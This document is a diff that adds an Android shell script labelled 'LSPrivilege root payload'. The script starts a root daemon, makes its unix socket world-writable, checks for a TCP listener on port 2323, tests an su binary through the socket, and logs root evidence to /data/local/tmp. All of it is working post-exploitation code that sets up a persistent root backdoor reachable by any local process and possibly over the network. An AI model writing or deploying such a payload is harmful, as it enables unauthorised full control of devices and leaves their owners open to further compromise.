@@ -1,0 +1,29 @@
+#!/system/bin/sh
+# LSPrivilege root payload: start rootd (unix socket + tcp) and publish su
+D=/data/local/tmp
+BIN=/system/bin
+export PATH=/system/bin:/system/xbin:/vendor/bin:/apex/com.android.runtime/bin
+
+{
+  echo "== payload $(date) =="
+  echo "uid=$(id -u) name=$(id -un) enforce=$(getenforce)"
+  grep -E 'Uid|Gid|Cap' /proc/self/status
+} > $D/root_evidence.txt 2>&1
+
+$BIN/chmod 755 $D/rootd $D/su 2>/dev/null
+$BIN/pkill -f "$D/rootd" 2>/dev/null
+$BIN/sleep 0.5
+$BIN/rm -f $D/rootd.sock
+$BIN/setsid $D/rootd </dev/null >/dev/null 2>&1 &
+$BIN/sleep 1
+$BIN/chmod 666 $D/rootd.sock 2>/dev/null
+{
+  echo "rootd_pid=$($BIN/pgrep -f "$D/rootd" | $BIN/head -1)"
+  ls -l $D/rootd.sock 2>&1
+  $BIN/ss -ltn 2>/dev/null | $BIN/grep 2323
+} >> $D/root_evidence.txt
+
+# smoke test through the socket, as this root shell
+echo "su_test=$($D/su -c 'id -u' 2>&1 | $BIN/head -1)" >> $D/root_evidence.txt
+$BIN/chmod 644 $D/root_evidence.txt
+exit 0
